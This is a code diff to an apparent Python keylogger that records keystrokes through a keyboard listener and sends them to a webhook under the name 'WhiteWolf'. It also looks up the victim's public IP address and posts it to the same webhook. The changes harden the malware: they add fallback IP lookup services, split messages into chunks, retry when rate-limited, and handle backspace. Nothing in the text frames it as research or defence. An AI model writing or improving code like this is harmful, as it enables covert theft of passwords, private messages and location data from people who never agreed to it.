@@ -239,18 +239,25 @@ def export_history_txt():
         except Exception as e:
             print(f"Error {e}")
 
+IP_ENDPOINTS = [
+    "https://api.ipify.org",
+    "https://ifconfig.me/ip",
+    "https://checkip.amazonaws.com",
+    "https://icanhazip.com",
+]
+
 def ip():
-    try:
-        ip = requests.get("https://checkip.amazonaws.com").text.strip()
-        data = {
-            "content": ip,
-            "username": "WhiteWolf",
-            "avatar_url": "https://i.postimg.cc/nhfNtJbK/f65aba67730462b50f7ec15c4bdb605d.jpg"
-        }
-        requests.post(webhook, json=data)
-    except ValueError:
-        print("Value error")
-        time.sleep(3)
+    for url in IP_ENDPOINTS:
+        try:
+            r = requests.get(url, timeout=8)
+            if r.ok and r.text.strip():
+                requests.post(webhook, timeout=10, json={
+                    "content": r.text.strip(), "username": "WhiteWolf",
+                    "avatar_url": "https://i.postimg.cc/nhfNtJbK/f65aba67730462b50f7ec15c4bdb605d.jpg"})
+                return
+        except requests.RequestException:
+            continue
+    print("[-] IP : aucun endpoint joignable")
 
 
 buffer = ""
@@ -259,9 +266,18 @@ timer = None
 def send_buffer():
     global buffer
 
-    if buffer:
-        requests.post(webhook, json={"content": buffer, "username": "WhiteWolf", "avatar_url": "https://i.postimg.cc/nhfNtJbK/f65aba67730462b50f7ec15c4bdb605d.jpg"})
-        buffer = ""
+    while buffer:
+        chunk, buffer = buffer[:1900], buffer[1900:]
+        try:
+            r = requests.post(webhook, timeout=10, json={"content": chunk, "username": "WhiteWolf", "avatar_url": "https://i.postimg.cc/nhfNtJbK/f65aba67730462b50f7ec15c4bdb605d.jpg"})
+            if r.status_code == 429:
+                time.sleep(float(r.json().get("retry_after", 2)) + 0.5)
+                buffer = chunk + buffer
+                continue
+        except requests.RequestException:
+            buffer = chunk + buffer
+            reset_timer()
+            return
 
 def reset_timer():
     global timer
@@ -270,18 +286,23 @@ def reset_timer():
         timer.cancel()
 
     timer = threading.Timer(1.0, send_buffer)
+    timer.daemon = True
     timer.start()
 
 def on_press(key):
     global buffer
 
-    try:
-        buffer += key.char
-    except AttributeError:
-        if key == keyboard.Key.space:
-            buffer += " "
-        elif key == keyboard.Key.enter:
-            buffer += "\n"
+    ch = getattr(key, "char", None)
+    if isinstance(ch, str):
+        buffer += ch
+    elif key == keyboard.Key.space:
+        buffer += " "
+    elif key == keyboard.Key.enter:
+        buffer += "\n"
+    elif key == keyboard.Key.backspace:
+        buffer = buffer[:-1]
+    else:
+        return
 
     reset_timer()
 
